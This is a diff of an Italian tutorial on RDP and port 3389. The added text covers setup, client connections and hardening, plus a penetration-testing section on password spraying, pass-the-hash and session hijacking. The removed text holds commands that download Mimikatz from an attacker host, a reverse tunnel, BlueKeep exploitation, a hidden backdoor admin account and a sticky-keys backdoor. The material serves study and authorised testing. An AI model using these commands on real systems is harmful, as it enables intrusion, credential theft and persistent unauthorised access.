@@ -1,10 +1,7 @@
 ---
-title: 'Porta 3389 RDP: cos’è il Remote Desktop, come funziona e rischi di sicurezza'
+title: "RDP e porta 3389: cos'è, come si usa e si attacca"
 slug: porta-3389-rdp
-description: >-
-  Scopri a cosa serve la porta 3389 RDP, come funzionano Remote Desktop, NLA e
-  CredSSP, quali rischi introduce l’esposizione del servizio e come si attaccano
-  o difendono brute force, BlueKeep e lateral movement.
+description: RDP è il Desktop remoto di Windows sulla porta 3389. Come attivarlo, collegarsi da PC, Mac e Linux, provarne la sicurezza e difenderlo, passo dopo passo.
 image: /porta-3389-rdp.webp
 draft: false
 date: 2026-04-03T00:00:00.000Z
@@ -15,437 +12,348 @@ subcategories:
 tags:
   - rdp
   - bluekeep
+lastmod: 2027-01-01T00:00:00.000Z
 ---
+RDP (Remote Desktop Protocol) è il protocollo che ti fa usare un computer Windows a distanza, con la porta 3389. Qui lo attivi, ti colleghi da ogni sistema, vedi come viene attaccato in un penetration test e come chiuderlo bene.
 
-RDP è il protocollo di accesso remoto desktop sviluppato da Microsoft, attivo di default sulla porta 3389 TCP/UDP. È il metodo standard per amministrare server Windows e per lo smart working aziendale. Nel penetration testing, RDP è un target primario per diverse ragioni: fornisce una sessione grafica completa (equivalente a sedersi davanti al computer), è esposto su Internet molto più spesso di quanto dovrebbe (oltre 4 milioni di istanze RDP esposte pubblicamente nel 2025), ha avuto vulnerabilità critiche di pre-authentication RCE (BlueKeep) ed è il vettore preferito per il brute force delle credenziali Windows. Una volta dentro via RDP, hai accesso completo al desktop: puoi lanciare [Mimikatz](/articoli/mimikatz/) per estrarre credenziali, accedere a share di rete, e muoverti lateralmente verso il [Domain Controller](/articoli/dcsync/).
+## Cos'è RDP e a cosa serve
 
-RDP è anche il protocollo più usato dai ransomware gang per l'accesso iniziale: credenziali RDP deboli comprate sui marketplace del dark web sono il vettore #1 per gli attacchi ransomware dal 2019 a oggi.
+RDP sta per **Remote Desktop Protocol**, il protocollo di Microsoft per usare un computer a distanza. Vedi il suo schermo, muovi il mouse e apri i programmi come se fossi seduto lì davanti. In Windows la funzione si chiama **Desktop remoto**.
 
-## Come Funziona RDP
+Lo usano i tecnici per gestire i server e chi lavora da casa per entrare nel PC dell'ufficio. Proprio per questo interessa anche a chi attacca: con una password valida ottiene un desktop completo.
 
-```
-Client RDP                           Server Windows (:3389)
-┌──────────────┐                     ┌────────────────────────┐
-│ mstsc.exe    │                     │  Terminal Services     │
-│ rdesktop     │ ── TLS/CredSSP ──► │  (RDP-Tcp listener)    │
-│ xfreerdp     │                     │                        │
-│ remmina      │ ◄── desktop ──────  │  Sessione interattiva  │
-└──────────────┘                     │  (come se fossi lì)    │
-                                     └────────────────────────┘
-```
+![Una connessione RDP passa dalla porta 3389](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgNTYwIDM5MyIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiBmb250LWZhbWlseT0iQXJpYWwsIEhlbHZldGljYSwgc2Fucy1zZXJpZiIgZGF0YS1zcGVjPSJbJnF1b3Q7c2VxdWVuY2UmcXVvdDssIFsmcXVvdDtJbCB0dW8gUEMgfCBQQyByZW1vdG8mcXVvdDssICZxdW90OzEgJmd0OyAyIHwgUmljaGllc3RhIHN1bGxhIHBvcnRhIDMzODkmcXVvdDssICZxdW90OzIgJmd0OyAxIHwgQ2hpZWRlIG5vbWUgdXRlbnRlIGUgcGFzc3dvcmQmcXVvdDssICZxdW90OzEgJmd0OyAyIHwgVGFzdGllcmEgZSBtb3VzZSZxdW90OywgJnF1b3Q7MiAmZ3Q7IDEgfCBJbW1hZ2luZSBkZWxsbyBzY2hlcm1vJnF1b3Q7XV0iPgogIDxkZWZzPgogICAgPG1hcmtlciBpZD0iYXJyb3ciIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZmZmZmYiLz4KICAgIDwvbWFya2VyPgogICAgPG1hcmtlciBpZD0iYXJyb3dSZWQiIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZjAxMDMiLz4KICAgIDwvbWFya2VyPgogIDwvZGVmcz4KICA8cmVjdCB3aWR0aD0iNTYwIiBoZWlnaHQ9IjM5MyIgZmlsbD0iIzZiMDAwMSIvPgogIDxsaW5lIHgxPSIxNDYiIHkxPSI3NSIgeDI9IjE0NiIgeTI9IjM4MSIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjEiIHN0cm9rZS1kYXNoYXJyYXk9IjYsNCIvPgogIDxsaW5lIHgxPSI0MTQiIHkxPSI3NSIgeDI9IjQxNCIgeTI9IjM4MSIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjEiIHN0cm9rZS1kYXNoYXJyYXk9IjYsNCIvPgogIDxyZWN0IHg9IjEzNy42MSIgeT0iODkiIHdpZHRoPSIyODQuNzgiIGhlaWdodD0iMzUiIHJ4PSI2IiBmaWxsPSIjMDAwMDAwIi8+CiAgPHRleHQgeD0iMjgwIiB5PSIxMTEiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPjEuIFJpY2hpZXN0YSBzdWxsYSBwb3J0YSAzMzg5PC90ZXh0PgogIDxsaW5lIHgxPSIxNDYiIHkxPSIxMzgiIHgyPSI0MTAiIHkyPSIxMzgiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIzIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93KSIvPgogIDxyZWN0IHg9IjExMC42NDYiIHk9IjE2MiIgd2lkdGg9IjMzOC43MDgiIGhlaWdodD0iMzUiIHJ4PSI2IiBmaWxsPSIjMDAwMDAwIi8+CiAgPHRleHQgeD0iMjgwIiB5PSIxODQiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPjIuIENoaWVkZSBub21lIHV0ZW50ZSBlIHBhc3N3b3JkPC90ZXh0PgogIDxsaW5lIHgxPSI0MTQiIHkxPSIyMTEiIHgyPSIxNTAiIHkyPSIyMTEiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIzIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93KSIvPgogIDxyZWN0IHg9IjE3Ni4xMyIgeT0iMjM1IiB3aWR0aD0iMjA3Ljc0IiBoZWlnaHQ9IjM1IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjI4MCIgeT0iMjU3IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjE4IiBmb250LXdlaWdodD0iNjAwIiBmaWxsPSIjZmZmZmZmIj4zLiBUYXN0aWVyYSBlIG1vdXNlPC90ZXh0PgogIDxsaW5lIHgxPSIxNDYiIHkxPSIyODQiIHgyPSI0MTAiIHkyPSIyODQiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIzIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93KSIvPgogIDxyZWN0IHg9IjE0NC41NDMiIHk9IjMwOCIgd2lkdGg9IjI3MC45MTMiIGhlaWdodD0iMzUiIHJ4PSI2IiBmaWxsPSIjMDAwMDAwIi8+CiAgPHRleHQgeD0iMjgwIiB5PSIzMzAiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPjQuIEltbWFnaW5lIGRlbGxvIHNjaGVybW88L3RleHQ+CiAgPGxpbmUgeDE9IjQxNCIgeTE9IjM1NyIgeDI9IjE1MCIgeTI9IjM1NyIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjMiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIi8+CiAgPHJlY3QgeD0iMjAiIHk9IjI0IiB3aWR0aD0iMjUyIiBoZWlnaHQ9IjUxIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIxNDYiIHk9IjU2LjUiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMjAiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiPklsIHR1byBQQzwvdGV4dD4KICA8cmVjdCB4PSIyODgiIHk9IjI0IiB3aWR0aD0iMjUyIiBoZWlnaHQ9IjUxIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSI0MTQiIHk9IjU2LjUiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMjAiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiPlBDIHJlbW90bzwvdGV4dD4KPC9zdmc+Cg==)
 
-RDP supporta due livelli di sicurezza:
+## Porta RDP: 3389 TCP e UDP
 
-* **NLA (Network Level Authentication)**: l'utente si autentica PRIMA di creare la sessione grafica (CredSSP). Blocca BlueKeep e riduce la superficie di attacco
-* **Standard RDP Security**: la sessione viene creata prima dell'autenticazione — più vulnerabile
+La porta predefinita è la **3389**. TCP apre la connessione e basta da solo. UDP, se è disponibile, rende l'immagine più fluida.
 
-## 1. Enumerazione
+Su Internet molti la spostano su un altro numero, per esempio [la 33389](/articoli/porta-33389-rdp-alternate/): riduce il rumore dei bot, ma una scansione la trova comunque.
 
-### Nmap
+## Come attivare RDP su Windows 11 e 10
+
+Il PC a cui vuoi collegarti deve avere **Windows Pro** o una versione per aziende. Quello da cui ti colleghi può avere qualsiasi edizione, anche Home.
+
+1. Apri **Impostazioni → Sistema → Desktop remoto**.
+2. Attiva la voce e premi **Conferma**.
+3. Segna il nome del PC che compare nella pagina.
+4. Scegli quali utenti possono entrare. Gli amministratori possono già farlo.
+
+> Non aprire la porta 3389 sul router di casa per raggiungere il PC da fuori. Usa prima una VPN, poi Desktop remoto.
+
+### RDP Wrapper su Windows Home: conviene?
+
+**RDP Wrapper** è un programma non ufficiale che prova ad abilitare Desktop remoto sulle edizioni Home. Non te lo consiglio: l'ultima versione pubblicata è del 2017, può smettere di funzionare dopo un aggiornamento di Windows e alcuni antivirus lo rimuovono. Meglio passare a Windows Pro o usare un altro programma di controllo remoto.
+
+## Come collegarsi con RDP da Windows, Mac e Linux
+
+| Da dove ti colleghi | Che cosa usare |
+| --- | --- |
+| Windows | **Connessione Desktop remoto**, già installata: cerca `mstsc` |
+| Mac, iPhone e iPad | **Windows App** di Microsoft |
+| Android | **Remote Desktop** di Microsoft |
+| Linux | FreeRDP oppure Remmina |
+
+Su Windows puoi aprirlo anche dal terminale. Se la porta è diversa, scrivila dopo i due punti:
 
 ```bash
-nmap -sV -p 3389 --script=rdp-ntlm-info,rdp-enum-encryption 10.10.10.40
+# Computer Windows (serve Windows Pro)
+mstsc /v:192.168.56.20
+# Porta diversa da 3389
+mstsc /v:192.168.56.20:3390
 ```
 
+Su Linux, con FreeRDP:
+
+```bash
+# Kali e Ubuntu
+sudo apt install freerdp2-x11
+xfreerdp /v:192.168.56.20 /u:alice /p:'Spring2027!' /cert:tofu
 ```
+
+`/cert:tofu` accetta il certificato la prima volta e ti avvisa se in seguito cambia. Nelle guide trovi spesso `/cert:ignore`: toglie ogni avviso, quindi usalo solo in laboratorio.
+
+### Programmi gratis per RDP
+
+| Programma | A che cosa serve |
+| --- | --- |
+| **Remote Desktop Connection Manager** | Di Microsoft, per Windows: tiene in ordine molti server |
+| **Remmina** | Su Linux, apre RDP, VNC e SSH da una sola finestra |
+| **Apache Guacamole** | Apre RDP dentro il browser, passando da un tuo server |
+| **Chrome Remote Desktop** | È di Google e **non usa RDP** né la porta 3389. Comodo anche dal telefono e su Windows Home |
+
+**Ctrl+Alt+Canc** agisce sul tuo computer, non su quello remoto. Da Windows, dentro la sessione, premi **Ctrl+Alt+Fine**.
+
+### RDP su Ubuntu: collegarsi a un PC Linux
+
+Succede anche il contrario: puoi entrare con RDP in un computer Linux. Installa il server **xrdp** con `sudo apt install xrdp`, serve un ambiente grafico già presente. Poi ti colleghi da Windows come a un altro PC.
+
+### Trasferire file con RDP
+
+Il modo più rapido è copiare e incollare. Per i file grandi collega una cartella del tuo PC: nella sessione appare come un disco.
+
+```bash
+# Collega la cartella locale tools: nella sessione appare come disco
+xfreerdp /v:192.168.56.20 /u:alice /p:'Spring2027!' /drive:tools,/home/kali/tools +clipboard
+```
+
+Da Windows trovi la stessa cosa in **Mostra opzioni → Risorse locali → Altro → Unità**. Fallo solo con computer di cui ti fidi: chi controlla quello remoto può leggere la cartella che hai collegato.
+
+## Cambiare la porta RDP
+
+Leggi prima il numero in uso, da PowerShell come amministratore:
+
+```bash
+Get-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name 'PortNumber'
+```
+
+Poi scegli quello nuovo e aprilo nel firewall:
+
+```bash
+$port = 3390
+Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name 'PortNumber' -Value $port
+New-NetFirewallRule -DisplayName 'RDP TCP 3390' -Direction Inbound -Protocol TCP -LocalPort $port -Action Allow
+New-NetFirewallRule -DisplayName 'RDP UDP 3390' -Direction Inbound -Protocol UDP -LocalPort $port -Action Allow
+```
+
+Riavvia il PC e collegati aggiungendo la porta. Cambiare numero **non è una difesa**: serve solo a ricevere meno tentativi automatici.
+
+## File RDP: che cosa sono e quando sono pericolosi
+
+Un file `.rdp` contiene le impostazioni di una connessione: indirizzo, utente, schermo, dischi da condividere. Con un doppio clic ti colleghi.
+
+È anche un trucco usato nel phishing. Ti arriva un file `.rdp` per email, lo apri e il tuo PC si collega al server di chi attacca, **condividendo dischi e appunti**. Da aprile 2026 Windows mostra una finestra di avviso e lascia spente le condivisioni: accendi solo quelle che ti servono.
+
+Se i file li distribuisci tu, firmali. Il primo comando prova la firma, il secondo la scrive nel file:
+
+```bash
+rdpsign /sha256 CERTIFICATE_THUMBPRINT /l office.rdp
+rdpsign /sha256 CERTIFICATE_THUMBPRINT office.rdp
+```
+
+La firma dice chi ha creato il file. Non dice che il server sia sicuro.
+
+## RDP, VNC, RDS e VPN: le differenze
+
+| Nome | Che cos'è | Quando serve |
+| --- | --- | --- |
+| **RDP** | Il protocollo di Microsoft per usare un PC a distanza | Lavorare su Windows |
+| **RDS** | Le funzioni di Windows Server che danno desktop e programmi a molte persone. Usa RDP | Aziende con tanti utenti |
+| [VNC](/articoli/porta-5900-vnc/) | Mostra lo schermo di quasi ogni sistema | Assistenza a chi è davanti al PC |
+| **VPN** | Collega il tuo PC a una rete, non a uno schermo | Raggiungere l'ufficio prima di usare RDP |
+
+## RDP non funziona: cosa controllare
+
+Sul computer remoto, da un prompt come amministratore:
+
+```bash
+# 0 = Desktop remoto attivo, 1 = spento
+reg query "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections
+# La riga rdp-tcp deve essere in ascolto
+qwinsta
+# Quale processo usa la porta
+netstat -ano | findstr ":3389"
+```
+
+| Problema | Causa probabile | Che cosa fare |
+| --- | --- | --- |
+| La connessione scade | Firewall, PC spento o indirizzo sbagliato | Controlla che la porta risponda dalla stessa rete |
+| Errore `0x204` da Mac o telefono | Il PC remoto non risponde | Guarda che Desktop remoto sia attivo e che il firewall lo lasci passare |
+| `fDenyTSConnections` torna a 1 | Un criterio di gruppo lo riscrive | Cambia il criterio, non il registro |
+| `rdp-tcp` non è in ascolto | Il servizio TermService è fermo | Riavvialo |
+| Password rifiutata | Utente non autorizzato o password vuota | Aggiungilo agli utenti di Desktop remoto |
+
+## RDP in un penetration test: la porta 3389
+
+Il primo passo è capire che cosa c'è dietro la porta e quali metodi di accesso accetta:
+
+```bash
+nmap -Pn -sV -p 3389 --script rdp-enum-encryption,rdp-ntlm-info 192.168.56.20
+```
+
+```text
 PORT     STATE SERVICE       VERSION
-3389/tcp open  ms-wbt-server Microsoft Terminal Services
-| rdp-ntlm-info:
-|   Target_Name: CORP
-|   NetBIOS_Domain_Name: CORP
-|   NetBIOS_Computer_Name: WS-01
-|   DNS_Domain_Name: corp.local
-|   DNS_Computer_Name: WS-01.corp.local
-|   Product_Version: 10.0.19041
-| rdp-enum-encryption:
+3389/tcp open  ms-wbt-server xrdp
+| rdp-enum-encryption: 
 |   Security layer
 |     CredSSP (NLA): SUCCESS
+|     CredSSP with Early User Auth: SUCCESS
 |     Native RDP: SUCCESS
+|     RDSTLS: SUCCESS
+|     SSL: SUCCESS
 |   RDP Encryption level: High
+|     128-bit RC4: SUCCESS
+|_  RDP Protocol Version:  RDP 5.x, 6.x, 7.x, or 8.x server
 ```
 
-**Intelligence critica dal NTLM info:**
+È il risultato di un nostro server di prova Linux. **NLA** (autenticazione prima del desktop) c'è, ma c'è anche **Native RDP**, il metodo vecchio: questo server accetta entrambi. Se vedi solo CredSSP, NLA è obbligatorio. Su Windows lo script `rdp-ntlm-info` può aggiungere nome del computer, dominio e versione, senza password.
 
-* **CORP** → nome del dominio Active Directory
-* **WS-01.corp.local** → FQDN della macchina → conferma che è in dominio
-* **Product\_Version 10.0.19041** → Windows 10/Server 2019 build 19041
-* **NLA: SUCCESS** → NLA è supportato (ma non necessariamente obbligatorio)
+### Provare le password senza farsi ingannare
 
-### Verifica se NLA è obbligatorio
+Nel laboratorio abbiamo dato a [Hydra](/articoli/hydra/) tre password per l'utente `prova`. Solo la terza era giusta.
 
 ```bash
-nmap -p 3389 --script=rdp-enum-encryption 10.10.10.40
+hydra -t 1 -l prova -P passwords.txt rdp://192.168.56.20
 ```
 
-Se `Native RDP: SUCCESS` e `CredSSP (NLA): SUCCESS` → il server accetta entrambi i metodi. Se solo CredSSP → NLA è obbligatorio.
+```text
+[WARNING] the rdp module is experimental. Please test, report - and if possible, fix.
+[3389][rdp] host: 127.0.0.1   login: prova   password: sbagliata1
+1 of 1 target successfully completed, 1 valid password found
+```
 
-### Screenshot RDP (senza credenziali)
+Hydra ha indicato come valida `sbagliata1`, che era **sbagliata**. Il suo modulo RDP è sperimentale e con questo server si confonde. Regola semplice: un risultato vale solo dopo un vero accesso.
+
+In un dominio Windows conviene provare **una password su molti utenti**, così non blocchi gli account:
 
 ```bash
-# rdp-sec-check
-rdp-sec-check 10.10.10.40:3389
+# Una sola password su tanti utenti
+nxc rdp 192.168.56.0/24 -u users.txt -p 'Spring2027!' --continue-on-success
+# Coppie già note: prima riga con prima riga
+nxc rdp 192.168.56.0/24 -u users.txt -p passwords.txt --no-bruteforce
 ```
 
-## 2. Credential Attack
-
-### Brute force con Hydra
+Prima chiedi la regola di blocco degli account: dopo quanti errori scatta e per quanto tempo. Quando trovi credenziali valide, NetExec può salvare un'immagine dello schermo come prova:
 
 ```bash
-hydra -l administrator -P /usr/share/wordlists/rockyou.txt 10.10.10.40 rdp -t 4 -W 5
+# Schermo dopo il login
+nxc rdp 192.168.56.20 -u alice -p 'Spring2027!' --screenshot --screentime 5
 ```
 
-`-t 4` limita i thread (RDP è lento) e `-W 5` aspetta 5 secondi tra tentativi per evitare il lockout.
+### Entrare con l'hash: Restricted Admin
 
-### Brute force con Crowbar
-
-Crowbar è specificamente progettato per RDP:
+Di solito RDP vuole la password vera. Se sul computer è attiva la modalità **Restricted Admin**, basta l'hash NTLM di un amministratore. È un [pass the hash](/articoli/pass-the-hash/) con il desktop:
 
 ```bash
-crowbar -b rdp -s 10.10.10.40/32 -u admin -C passwords.txt -n 1
+xfreerdp /v:192.168.56.20 /u:administrator /pth:8846f7eaee8fb117ad06bdd830b7586c
 ```
 
-### Password spray
+Se è spenta e hai già un altro accesso da amministratore, il valore da cambiare è questo. Segnalo nel report e riportalo com'era alla fine:
 
 ```bash
-# Testa una password su molti utenti (evita lockout)
-crowbar -b rdp -s 10.10.10.0/24 -U users.txt -c 'Corp2026!' -n 1
+reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /d 0 /t REG_DWORD
 ```
+
+### RDP hijacking: prendere la sessione di un altro
+
+Chi chiude la finestra senza uscire lascia la sessione aperta. Con i permessi di **SYSTEM** puoi riprenderla **senza la sua password**:
 
 ```bash
-# Con crackmapexec
-crackmapexec rdp 10.10.10.0/24 -u users.txt -p 'Corp2026!'
+# Chi è collegato e con quale ID
+query session
+# Da SYSTEM: porta la sessione 2 dentro la tua
+tscon 2 /dest:rdp-tcp#5
 ```
 
-```
-RDP    10.10.10.40  3389  WS-01   [+] CORP\j.smith:Corp2026! (Pwn3d!)
-```
+Se in quella lista c'è un amministratore di dominio, hai trovato una strada verso tutta la rete. Le sue credenziali possono essere ancora in memoria, dove le legge [Mimikatz](/articoli/mimikatz/).
 
-`(Pwn3d!)` significa che l'utente ha i permessi per accedere via RDP (membro di Remote Desktop Users o Administrators).
+### Credenziali salvate e file dimenticati
 
-### Credenziali da altre fonti
-
-Le credenziali per RDP sono credenziali Windows — se le trovi altrove, funzionano:
-
-* [Mimikatz](/articoli/mimikatz/) da un'altra macchina → hash NTLM o password in chiaro
-* [DCSync](/articoli/dcsync/) → hash di qualsiasi utente
-* [Kerberoasting](/articoli/active-directory/) → password di service account
-* Database dump → credential reuse
-
-## 3. Connessione RDP
-
-### Con credenziali
+Dopo un accesso, guarda che cosa ha salvato l'utente:
 
 ```bash
-# xfreerdp (Linux — il più usato)
-xfreerdp /v:10.10.10.40 /u:j.smith /p:'Corp2026!' /d:CORP /cert:ignore
-```
-
-```bash
-# Con hash NTLM (Pass-the-Hash via RDP)
-xfreerdp /v:10.10.10.40 /u:administrator /pth:64f12cddaa88057e06a81b54e73b949b /d:CORP /cert:ignore
-```
-
-**Pass-the-Hash via RDP** richiede che il target abbia "Restricted Admin Mode" abilitato. Se non è abilitato:
-
-```
-# Sul target (se hai già accesso):
-reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
-```
-
-```bash
-# rdesktop (alternativa)
-rdesktop -u j.smith -p 'Corp2026!' -d CORP 10.10.10.40
-```
-
-```bash
-# Da Windows
-mstsc /v:10.10.10.40
-```
-
-### Opzioni utili xfreerdp
-
-```bash
-# Condividi una directory locale (utile per trasferire tool)
-xfreerdp /v:10.10.10.40 /u:admin /p:pass /d:CORP /cert:ignore /drive:share,/tmp/tools
-
-# Dimensione finestra
-xfreerdp /v:10.10.10.40 /u:admin /p:pass /size:1920x1080 /cert:ignore
-
-# Admin mode (console session)
-xfreerdp /v:10.10.10.40 /u:admin /p:pass /admin /cert:ignore
-```
-
-## 4. Post-Authentication — Cosa Fare con una Sessione RDP
-
-### Mimikatz — Credential Extraction
-
-Con una sessione RDP come administrator locale:
-
-```
-mimikatz.exe
-mimikatz # privilege::debug
-mimikatz # sekurlsa::logonpasswords
-```
-
-Estrae password in chiaro e hash NTLM di tutti gli utenti che hanno fatto login sulla macchina. Per la [guida Mimikatz completa](/articoli/mimikatz/).
-
-### Trasferire tool
-
-```bash
-# Via shared drive (se hai usato /drive)
-# I file appaiono in \\tsclient\share\ nella sessione RDP
-
-# Via PowerShell (dal target)
-powershell -c "(New-Object Net.WebClient).DownloadFile('http://10.10.10.200/mimikatz.exe','C:\temp\m.exe')"
-
-# Via certutil (LoLBin)
-certutil -urlcache -split -f http://10.10.10.200/mimikatz.exe C:\temp\m.exe
-```
-
-### Enumerazione locale
-
-```powershell
-# Utente e privilegi
-whoami /all
-
-# Utenti locali
-net user
-
-# Gruppi amministratori
-net localgroup Administrators
-
-# Info dominio
-systeminfo | findstr Domain
-net user /domain
-
-# Sessioni attive (altri utenti connessi)
-query user
-```
-
-```
- USERNAME    SESSIONNAME   ID  STATE   IDLE TIME  LOGON TIME
->j.smith     rdp-tcp#0      1  Active         .   1/15/2026 10:00
- admin       rdp-tcp#1      2  Disc          5    1/15/2026 09:00
-```
-
-`admin` ha una sessione disconnessa — i suoi token e credenziali sono ancora in memoria. [Mimikatz](/articoli/mimikatz/) li può estrarre.
-
-### Session Hijacking
-
-Se sei SYSTEM, puoi prendere il controllo della sessione di un altro utente senza conoscere la password:
-
-```
-# Diventa SYSTEM
-psexec -s -i cmd.exe
-
-# Prendi la sessione dell'utente admin (session ID 2)
-tscon 2 /dest:console
-```
-
-Oppure con Mimikatz:
-
-```
-mimikatz # ts::sessions
-mimikatz # token::elevate
-mimikatz # ts::remote /id:2
-```
-
-Ti trovi nella sessione desktop di `admin` — vedi il suo desktop, le sue applicazioni aperte, i suoi file.
-
-## 5. BlueKeep e Vulnerabilità RDP
-
-### CVE-2019-0708 — BlueKeep
-
-Pre-authentication RCE su sistemi non patchati: Windows 7, Windows Server 2008/2008 R2, Windows XP, Windows Vista. **Non richiede credenziali.**
-
-```bash
-# Verifica vulnerabilità
-nmap -p 3389 --script=rdp-vuln-ms12-020 10.10.10.40
-```
-
-```bash
-# Scanner BlueKeep
-msfconsole -q
-msf6 > use auxiliary/scanner/rdp/cve_2019_0708_bluekeep
-msf6 > set RHOSTS 10.10.10.40
-msf6 > run
-```
-
-```
-[+] 10.10.10.40:3389 - The target is vulnerable.
-```
-
-```bash
-# Exploitation
-msf6 > use exploit/windows/rdp/cve_2019_0708_bluekeep_rce
-msf6 > set RHOSTS 10.10.10.40
-msf6 > set TARGET 2  # Scegli il target OS corretto
-msf6 > run
-```
-
-**Attenzione:** l'exploit BlueKeep può causare BSOD. Testa con cautela e solo con autorizzazione esplicita.
-
-### CVE-2019-1181/1182 — DejaBlue
-
-Simile a BlueKeep ma colpisce versioni più recenti: Windows 10, Server 2019. Meno exploit pubblici ma la vulnerabilità è confermata.
-
-### CVE-2012-0002 — MS12-020
-
-DoS via RDP — crash del servizio. Non dà accesso ma conferma che il servizio è vulnerabile.
-
-## 6. RDP nel Lateral Movement
-
-### Con crackmapexec
-
-```bash
-# Testa credenziali su tutta la subnet via RDP
-crackmapexec rdp 10.10.10.0/24 -u administrator -H 64f12cddaa88057e06a81b54e73b949b
-```
-
-```
-RDP  10.10.10.40  3389  WS-01   [+] CORP\administrator:hash (Pwn3d!)
-RDP  10.10.10.41  3389  WS-02   [+] CORP\administrator:hash (Pwn3d!)
-RDP  10.10.10.50  3389  SRV-01  [+] CORP\administrator:hash (Pwn3d!)
-```
-
-Hash dell'administrator funziona su 3 macchine — local admin password identica (immagine clonata, niente [LAPS](/articoli/active-directory/)).
-
-### RDP → Mimikatz → Hash DA → DCSync
-
-```
-1. RDP su workstation come admin locale
-2. Mimikatz → sekurlsa::logonpasswords → trova hash Domain Admin
-3. DCSync dal DC → hash krbtgt → Golden Ticket
-4. Dominio compromesso
-```
-
-Questo è il percorso classico di escalation in Active Directory tramite RDP. Per il [DCSync completo](/articoli/dcsync/).
-
-### RDP + Port Forwarding
-
-Se hai accesso RDP a una macchina nella rete interna, puoi usarla come pivot:
-
-```bash
-# SSH tunnel attraverso la macchina con RDP
-# (se SSH è disponibile sulla macchina)
-ssh -L 3306:db-internal.corp.local:3306 admin@10.10.10.40
-
-# Oppure chisel per tunnel via RDP
-# Upload chisel.exe sulla macchina target
-# Sul target: chisel.exe client 10.10.10.200:8080 R:socks
-# Sul tuo host: chisel server -p 8080 --reverse
-```
-
-## 7. Persistence via RDP
-
-### Abilitare RDP (se disabilitato)
-
-```powershell
-# Via registry
-reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
-
-# Apri il firewall
-netsh advfirewall firewall set rule group="Remote Desktop" new enable=yes
-
-# Aggiungi utente al gruppo Remote Desktop Users
-net localgroup "Remote Desktop Users" backdoor /add
-```
-
-### Creare un utente nascosto
-
-```powershell
-# Crea utente
-net user backdoor$ P@ssw0rd123! /add
-
-# Il $ alla fine nasconde l'utente da "net user"
-# Aggiungi ai gruppi
-net localgroup Administrators backdoor$ /add
-net localgroup "Remote Desktop Users" backdoor$ /add
-```
-
-### Sticky Keys Backdoor
-
-Sostituisci `sethc.exe` (Sticky Keys) con `cmd.exe`. Alla schermata di login, premi Shift 5 volte → ottieni una command prompt come SYSTEM.
-
-```powershell
-# Backup e sostituzione
-copy C:\Windows\System32\sethc.exe C:\Windows\System32\sethc.exe.bak
-copy C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe /Y
-```
-
-Funziona anche sulla schermata di login pre-autenticazione — shell SYSTEM senza credenziali.
-
-## 8. Raccogliere Credenziali RDP Salvate
-
-### Sul client (macchina da cui ci si connette)
-
-```powershell
-# Credenziali RDP salvate in Credential Manager
+# Credenziali salvate dall'utente
 cmdkey /list
+# File di connessione nelle cartelle degli utenti
+dir C:\Users\*.rdp /s /b
 ```
 
-```
-Target: TERMSRV/10.10.10.40
-User: CORP\admin
-```
